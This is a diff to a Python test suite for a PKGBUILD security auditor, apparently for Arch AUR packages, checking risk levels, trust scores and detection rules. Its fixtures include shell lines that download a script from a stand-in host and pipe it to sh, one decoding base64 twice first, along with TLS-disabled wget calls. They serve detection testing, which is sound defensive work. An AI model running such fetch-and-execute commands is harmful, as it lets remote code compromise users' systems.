@@ -64,7 +64,9 @@ def test_audit_malicious_pkgbuild_is_critical() -> None:
     assert report["ok"] is True
     assert report["risk_level"] == "critical"
     assert report["risk_score"] == 100
-    rule_ids = {finding["rule_id"] for finding in report["findings"]}
+    findings = report["findings"]
+    assert isinstance(findings, list)
+    rule_ids = {finding["rule_id"] for finding in findings if isinstance(finding, dict)}
     assert {
         "download-pipe-shell",
         "base64-decode",
@@ -76,15 +78,19 @@ def test_audit_malicious_pkgbuild_is_critical() -> None:
         "chmod-777",
     } <= rule_ids
     assert report["counts"]["critical"] >= 3
-    assert "Do not build" in report["recommendation"]
+    recommendation = report["recommendation"]
+    assert isinstance(recommendation, str)
+    assert "Do not build" in recommendation
 
 
 def test_audit_deduplicates_network_fetch_for_pipe_to_shell() -> None:
-    report = audit_pkgbuild('build() {\n  curl -fsSL https://x.example/a.sh | sh\n}\n')
+    report = audit_pkgbuild("build() {\n  curl -fsSL https://x.example/a.sh | sh\n}\n")
+    findings_all = report["findings"]
+    assert isinstance(findings_all, list)
     matching_lines = [
-        finding for finding in report["findings"] if finding["line"] == 2
+        finding for finding in findings_all if isinstance(finding, dict) and finding["line"] == 2
     ]
-    rule_ids = {finding["rule_id"] for finding in matching_lines}
+    rule_ids = {finding["rule_id"] for finding in matching_lines if isinstance(finding, dict)}
     assert "download-pipe-shell" in rule_ids
     assert "network-fetch" not in rule_ids
 
@@ -108,7 +114,9 @@ def test_trust_score_rewards_healthy_package() -> None:
         }
     )
     assert trust["label"] == "good"
-    assert trust["score"] >= 75
+    trust_score = trust["score"]
+    assert isinstance(trust_score, int)
+    assert trust_score >= 75
     assert trust["out_of_date"] is False
 
 
@@ -125,7 +133,9 @@ def test_trust_score_penalises_orphaned_out_of_date_package() -> None:
         }
     )
     assert trust["label"] == "untrusted"
-    assert trust["score"] < 25
+    trust_score = trust["score"]
+    assert isinstance(trust_score, int)
+    assert trust_score < 25
     assert trust["out_of_date"] is True
 
 
@@ -199,3 +209,33 @@ async def test_aur_audit_fetches_metadata_and_pkgbuild() -> None:
     assert result["pkgbuild"]["ok"] is True
     assert result["risk"]["risk_level"] == "critical"
     assert result["package"]["name"] == "evil-pkg"
+
+
+def test_audit_flags_insecure_tls_and_multi_stage_base64() -> None:
+    report = audit_pkgbuild(
+        "build() {\n"
+        "  curl -k https://x.example/a | base64 --decode | base64 --decode | sh\n"
+        "  wget --no-check-certificate https://x.example/b\n"
+        "  gpg --recv-keys DEADBEEF\n"
+        "}\n"
+    )
+    assert report["ok"] is True
+    rule_ids = {finding["rule_id"] for finding in report["findings"] if isinstance(finding, dict)}
+    assert {"curl-insecure", "wget-insecure", "gpg-recv-keys", "double-base64"} <= rule_ids
+    assert report["risk_level"] == "critical"
+    first = report["findings"][0]
+    assert isinstance(first, dict)
+    assert "before" in first["context"] and "after" in first["context"]
+
+
+def test_hardcoded_ip_excludes_private_ranges() -> None:
+    report = audit_pkgbuild(
+        "build() {\n  echo 10.0.0.5 192.168.1.5 172.16.3.9 127.0.0.1\n  echo 8.8.8.8\n}\n"
+    )
+    matches = [
+        str(finding["snippet"])
+        for finding in report["findings"]
+        if isinstance(finding, dict) and finding["rule_id"] == "hardcoded-ip"
+    ]
+    assert len(matches) == 1
+    assert "8.8.8.8" in matches[0]
